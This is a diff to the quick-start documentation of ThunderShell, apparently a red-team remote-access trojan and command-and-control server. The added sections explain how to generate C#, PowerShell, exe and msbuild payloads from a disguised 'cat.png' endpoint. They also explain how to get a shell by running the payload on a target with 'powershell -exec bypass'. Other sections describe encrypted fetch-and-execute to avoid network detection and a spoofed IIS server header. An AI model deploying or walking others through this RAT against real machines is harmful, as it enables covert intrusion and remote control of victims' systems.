@@ -5,8 +5,11 @@
    * [HTTPS Configuration](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-https-configuration)
 3. [Starting The Server](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#3-starting-the-server)
 4. [Using ThunderShell](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#4-using-thundershell)
+   * [Generating Payloads](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-generating-payloads)
+   * [Getting A Shell](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-getting-a-shell)
    * [CLI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-cli)
    * [WEB GUI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#-web-gui)
+
 
 ## 1. Installation
 Oneliner that will fetch ThunderShell and install it.
@@ -34,13 +37,13 @@ First, the configuration file needs to be configured properly. Here is an exampl
     "aliases": {
         "myalias": ""
     },
-    "callback-url": "http://192.168.0.1:8443/",
+    "callback-url": "http://192.168.0.3:8443/",
     "cli-sync-delay": 5,
-    "gui-host": "192.168.0.1",
+    "gui-host": "127.0.0.1",
     "gui-port": 13337,
     "http-default-404": "default.html",
     "http-download-path": "cat.png",
-    "http-host": "192.168.0.1",
+    "http-host": "192.168.0.3",
     "http-port": 8443,
     "http-profile": "profile.json",
     "http-server": "Microsoft-IIS/7.5",
@@ -54,7 +57,7 @@ First, the configuration file needs to be configured properly. Here is an exampl
 
 The `server-password` and `encryption-key` are generated automatically after the first successful initiation.
 
-#### HTTPS Configuration
+### HTTPS Configuration
 
 If `https-enabled` is `on`, `https-cert-path` must point to a PEM file with this structure:
 
@@ -79,7 +82,55 @@ $ python3 ThunderShell.py default.json MrUn1k0d3r
 
 ## 4. Using ThunderShell
 
-#### CLI
+### Generating Payloads
+
+Currently ThunderShell supports:
+
+* `C#` as `cs`
+* `powershell` as `ps`
+* `C# exe` as `exe`
+* `msbuild` as `msbuild`
+
+Note that the default option is powershell `ps`
+
+ThunderShell generates payloads through the web interface. The endpoint is defined by the `http-download-path` variable.
+Based on the configuration file, to generate a payload simply browse to:
+```
+http://192.168.0.3:8443/cat.png
+```
+
+The endpoint supports several options that can be added to the url http://192.168.0.3:8443/cat.png/type/delay/
+
+`type` supports `msbuild`, `cs`, `ps` and `exe` for now. `delay` is the amount of sleep (in milliseconds) between each callback. Its default value is `10000` (10 seconds).
+
+The endpoint is also responsible of setting the callback URL based on the `callback-url` defined in the configuration. You can have a proxy in front of your server that have a different URL.
+
+### Getting A Shell
+
+There are several way of executing the RAT on the target. One simple example is to use powershell:
+
+```
+http://192.168.0.3:8443/cat.png/ps/
+```
+
+Once the file is saved. Execute it using the following command
+
+```
+powershell -exec bypass import-module .\file.ps1
+```
+
+The executable can be used directly
+
+```
+http://192.168.0.3:8443/cat.png/exe/
+```
+
+The raw C# data can be downloaded and modified manually
+```
+http://192.168.0.3:8443/cat.png/cs/
+```
+
+### CLI
 The example below executes Windows and Powershell commmands directly without invoking `powershell.exe`. The `fetch` command is used to obfuscate the powershell script. The server will download the data from the link specified, then encrypt it using the RC4 key and send it to the client. The client will then perform decryption and execute the code avoiding network detection.
 
 ```
@@ -230,5 +281,6 @@ URL=http://go.microsoft.com/fwlink/p/?LinkId=255142
 (DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
 ```
 
-#### WEB GUI
+### WEB GUI
 TODO
+
